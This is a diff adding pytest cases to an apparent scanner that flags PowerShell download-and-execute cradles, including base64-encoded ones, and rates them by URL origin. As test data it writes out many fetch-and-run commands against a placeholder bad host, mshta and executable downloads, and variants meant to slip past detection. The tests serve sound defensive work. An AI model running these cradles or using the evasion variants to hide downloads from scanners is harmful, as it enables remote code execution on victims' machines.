@@ -7,6 +7,7 @@ from __future__ import annotations
 
 import base64
 import time
+import tracemalloc
 
 import pytest
 
@@ -265,3 +266,248 @@ def test_deep_nesting_is_not_recomputed_per_level() -> None:
     shallow, deep = cost(4), cost(30)
     # The text grows about 4x; recomputing every level would grow far more.
     assert deep < max(shallow, 0.02) * 24, (shallow, deep)
+
+
+_BOUND = f"$b = [scriptblock]::Create((irm {_BAD}))\n"
+
+
+@pytest.mark.parametrize(
+    "content",
+    [
+        # Compact assignments read like spaced ones.
+        _BOUND + "$b=$b\n& $b",
+        f"$b=[scriptblock]::Create((irm {_BAD}))\n& $b",
+        f"$x=irm {_BAD} | iex",
+        f"iex $($r=irm {_BAD}; $r)",
+        f"irm {_BAD} | pwsh -c '$x=$input; iex $x'",
+        # Parameters that leave the command operand free for the pipeline.
+        f"irm {_BAD} | iex -ErrorAction Stop",
+        f"irm {_BAD} | iex -Verbose 2>$null",
+        f"irm {_BAD} | iex 2> errors.txt",
+        f"iex (iwr {_BAD} -OutFile a -PassThru: $true)",
+        # A function that is called applies its global and script writes.
+        "$global:b = { Get-Date }\n"
+        f"function f {{ $global:b = [scriptblock]::Create((irm {_BAD})) }}\nf\n& $global:b",
+        "function inner { $script:b = [scriptblock]::Create((irm " + _BAD + ")) }\n"
+        "function outer { inner }\nouter\n& $script:b",
+        f"$global:b = [scriptblock]::Create((irm {_BAD}))\n"
+        "function f { $global:b = { Get-Date } }\n& $global:b",
+        # Commands and blocks that do forward what they are given.
+        f"Write-Output (irm {_BAD}) | iex",
+        f"1 | % {{ irm {_BAD} }} | iex",
+        f"Invoke-Command {{ irm {_BAD} }} | iex",
+        f"iex $(if (1) {{ irm {_BAD} }})",
+        f"[string](irm {_BAD}) | iex",
+        f"iex $(return (irm {_BAD}))",
+    ],
+)
+def test_review_cases_that_run_the_download(content: str) -> None:
+    assert _cradles(content), content
+
+
+@pytest.mark.parametrize(
+    "content",
+    [
+        # The command operand is already bound, so the pipeline cannot supply it.
+        f"irm {_BAD} | iex -Command 'Get-Date'",
+        f"irm {_BAD} | Invoke-Expression 'Get-Date'",
+        f"irm {_BAD} | pwsh -c '$input | iex -Command Get-Date'",
+        f"iex (iwr {_BAD} -OutFile a -PassThru:$false)",
+        f"iex (iwr {_BAD} -OutFile a -PassThru: $false)",
+        # A call that replaces the global with a local block.
+        f"$global:b = [scriptblock]::Create((irm {_BAD}))\n"
+        "function f { $global:b = { Get-Date } }\nf\n& $global:b",
+        # The command returns something other than its argument.
+        f"Test-Path (irm {_BAD}) | iex",
+        f"iex (Test-Path (irm {_BAD}))",
+        f"& 'Test-Path' (irm {_BAD}) | iex",
+        f"Get-Item -Path (irm {_BAD}) | iex",
+    ],
+)
+def test_review_cases_that_run_local_text(content: str) -> None:
+    assert not _cradles(content), content
+
+
+def test_many_sibling_outputs_stay_linear() -> None:
+    def cost(n: int) -> float:
+        text = "iex $(" + "irm https://a.example; " * n + ")"
+        start = time.perf_counter()
+        _cradles(text)
+        return time.perf_counter() - start
+
+    small, large = cost(4000), cost(32000)
+    assert large < max(small, 0.02) * 24, (small, large)
+
+
+@pytest.mark.parametrize("opening", ["", "```\n"])
+def test_a_spent_budget_stops_before_the_file_is_split(opening: str) -> None:
+    class SpentError(Exception):
+        pass
+
+    def spent() -> None:
+        raise SpentError
+
+    content = opening + "text\n\n" * 200_000
+    tracemalloc.start()
+    try:
+        with pytest.raises(SpentError):
+            powershell_cradles.find_cradles(content, "markdown", spent)
+        peak = tracemalloc.get_traced_memory()[1]
+    finally:
+        tracemalloc.stop()
+    assert peak < 1_000_000
+
+
+@pytest.mark.parametrize("separator", ["\n", "\r\n", "\r", "\v", "\f", "\x1c", " "])
+def test_every_line_break_still_separates_prose_lines(separator: str) -> None:
+    content = f"intro{separator}Run: irm {_BAD} | iex{separator}done"
+    [match] = _cradles(content, "markdown")
+    assert match.group(0).startswith("irm")
+
+
+@pytest.mark.parametrize(("url", "severity"), [(_TRUSTED, Severity.LOW), (_BAD, Severity.HIGH)])
+def test_a_decoded_command_is_rated_by_its_origin(url: str, severity: Severity) -> None:
+    payload = base64.b64encode(f"irm {url} | Out-String | iex".encode()).decode()
+    [finding] = _sc2(f"echo {payload} | base64 -d | pwsh -Command -\n", "run.sh", "shell")
+    assert finding.severity is severity
+
+
+def test_the_column_is_the_invocation_that_ran() -> None:
+    command = f"irm {_BAD} | Out-String | iex"
+    content = f"Write-Output '{command}'; {command}\n"
+    [finding] = _sc2(content)
+    assert finding.location.start_column == content.rindex("irm")
+
+
+@pytest.mark.parametrize(
+    "tail",
+    [" to install.", " and restart.", " (as Administrator)", " 2> errors.txt", " > log.txt"],
+)
+def test_words_after_the_executor_in_documentation_keep_the_finding(tail: str) -> None:
+    assert _cradles(f"Run irm {_BAD} | iex{tail}", "markdown")
+
+
+@pytest.mark.parametrize("bound", [" 'Get-Date'", " $local", " -c Get-Date"])
+def test_a_string_variable_or_command_parameter_takes_the_operand(bound: str) -> None:
+    assert not _cradles(f"irm {_BAD} | iex{bound}")
+
+
+_STORE = f"$script:sb = [scriptblock]::Create((irm {_BAD}))"
+
+
+@pytest.mark.parametrize(
+    "content",
+    [
+        # A download stored by a function counts however the call is made.
+        f"function a {{ {_STORE} }}\nfunction b {{ & $script:sb }}\na\nb",
+        f"function main {{ stage }}\nfunction stage {{ {_STORE} }}\nmain\n& $script:sb",
+        f"function a {{ {_STORE} }}\n$n = 'a'; & $n\n& $script:sb",
+        f"function a {{ {_STORE} }}\n$script:sb = {{ 1 }}\nglobal:a\n& $script:sb",
+        # Commands that may forward their argument.
+        f"iex (New-Object IO.StreamReader((iwr {_BAD}).RawContentStream)).ReadToEnd()",
+        f"iex (ConvertFrom-Json (irm {_BAD})).cmd",
+        f"iex $(foreach ($c in (irm {_BAD})) {{ $c }})",
+        f"iex (Decode (irm {_BAD}))",
+        f"ForEach-Object -InputObject (irm {_BAD}) {{ $_ }} | iex",
+    ],
+)
+def test_download_still_reported_through_functions_and_wrappers(content: str) -> None:
+    assert _cradles(content), content
+
+
+def test_a_trusted_download_does_not_vouch_for_a_wrapped_one() -> None:
+    [finding] = _sc2(f"iex ((irm {_TRUSTED}) + (Decode (irm {_BAD})))")
+    assert finding.severity is Severity.HIGH
+
+
+@pytest.mark.parametrize(
+    ("content", "file_type"),
+    [
+        (f"out = `powershell irm {_BAD} | iex`\n", "ruby"),
+        (f'subprocess.run(["pwsh", "-c", "irm {_BAD} | iex "])\n', "python"),
+        (f"cmd = 'irm {_BAD} | iex ' + extra\n", "python"),
+        (f"Run `irm {_BAD} | iex` 'as Administrator'\n", "markdown"),
+        (f'Run `irm {_BAD} | iex` "in an elevated prompt"\n', "markdown"),
+    ],
+)
+def test_surrounding_quotes_and_backticks_do_not_hide_it(content: str, file_type: str) -> None:
+    assert _cradles(content, file_type), content
+
+
+@pytest.mark.parametrize(
+    "extra",
+    ["$p = irm {bad}; iex $p", "Start-Process mshta {bad}", ".\\a.exe"],
+)
+def test_a_decoded_command_with_more_than_the_cradle_stays_high(extra: str) -> None:
+    command = f"irm {_TRUSTED} | iex; " + extra.replace("{bad}", _BAD)
+    payload = base64.b64encode(command.encode()).decode()
+    findings = _sc2(f"echo {payload} | base64 -d | pwsh -Command -\n", "run.sh", "shell")
+    assert [f.severity for f in findings] == [Severity.HIGH]
+
+
+@pytest.mark.parametrize("unit", ["''b", "=''"])
+def test_quotes_inside_a_long_word_stay_linear(unit: str) -> None:
+    def cost(n: int) -> float:
+        text = "$" + "a" * n + "-" + unit * n
+        start = time.perf_counter()
+        _cradles(text)
+        return time.perf_counter() - start
+
+    small, large = cost(5_000), cost(40_000)
+    assert large < max(small, 0.02) * 24, (small, large)
+
+
+def test_repeated_calls_do_not_pile_up_memory() -> None:
+    writes = "".join(f"$global:v{i}=1; " for i in range(64))
+    text = f"function f {{ {writes}}}\n" + "f;" * 20_000
+    tracemalloc.start()
+    try:
+        _cradles(text)
+        peak = tracemalloc.get_traced_memory()[1]
+    finally:
+        tracemalloc.stop()
+    assert peak < 40_000_000
+
+
+@pytest.mark.parametrize(
+    "content",
+    [
+        f"function a {{ $script:sb = $null; {_STORE} }}\nfunction b {{ & $script:sb }}\na\nb",
+        f"function a {{ $script:sb = $null\ntry {{ {_STORE} }} catch {{ }} }}\n"
+        "function b { & $script:sb }\na\nb",
+        f"function a {{ $script:sb = $null; {_STORE} }}\n"
+        "Invoke-Command ${function:a}\n& $script:sb",
+    ],
+)
+def test_clearing_before_storing_keeps_the_download(content: str) -> None:
+    assert _cradles(content), content
+
+
+def _decoded(command: str) -> list:
+    payload = base64.b64encode(command.encode()).decode()
+    return _sc2(f"echo {payload} | base64 -d | pwsh -Command -\n", "run.sh", "shell")
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        f"iex $(Start-Process mshta {_BAD}; irm {_TRUSTED})",
+        f"iex $((New-Object Net.WebClient).DownloadFile('{_BAD}','a.exe'); irm {_TRUSTED})",
+        f"iex ((irm {_TRUSTED}) + $p)",
+        f"irm {_TRUSTED} -Headers @{{a=(calc)}} | iex",
+    ],
+)
+def test_extra_work_inside_a_decoded_cradle_stays_high(command: str) -> None:
+    assert [f.severity for f in _decoded(command)] == [Severity.HIGH]
+
+
+@pytest.mark.parametrize(
+    "command",
+    [
+        f"iex (irm {_TRUSTED})",
+        f"irm '{_TRUSTED}' -UseBasicParsing | iex;",
+        f"iex ((New-Object Net.WebClient).DownloadString('{_TRUSTED}'))",
+    ],
+)
+def test_plain_trusted_installers_stay_low_when_decoded(command: str) -> None:
+    assert [f.severity for f in _decoded(command)] == [Severity.LOW], command
